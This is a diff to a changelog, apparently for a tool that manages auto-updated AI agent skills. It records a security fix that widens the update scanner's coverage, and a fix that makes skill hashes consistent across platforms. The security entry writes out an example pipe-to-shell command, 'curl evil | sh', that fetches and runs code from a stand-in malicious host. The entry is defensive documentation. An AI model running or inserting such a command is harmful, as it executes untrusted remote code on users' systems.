@@ -28,6 +28,11 @@
 - `status --agents` gives a `reason` for every `invalid`, `drifted` or `external_link` entry.
 
 ### Fixed
+- Security: `library auto-safe` (and the scheduled update timer) now scans the whole updated skill tree, as `audit`
+  does. Before, it checked only `SKILL.md` and files directly under `scripts/`, so a risky pattern added to
+  `references/*.md` or to an existing nested script (`scripts/sub/*.sh`) was applied without review. An update is
+  also held when a finding sits in a file it edits (`curl ok | sh` → `curl evil | sh` keeps the same label), or
+  when it adds or edits a file the scan cannot read (a NUL byte in the first 8 KB, or over 2 MB).
 - Skill hashes are the same on Windows, Linux and macOS: symlink targets are hashed with forward slashes, import
   checkouts keep LF line endings, and every project gets the `-text` `.gitattributes` files, not only copy-mode
   projects. A manifest written on Windows for a skill that contains a symlink shows the skill as changed once; run
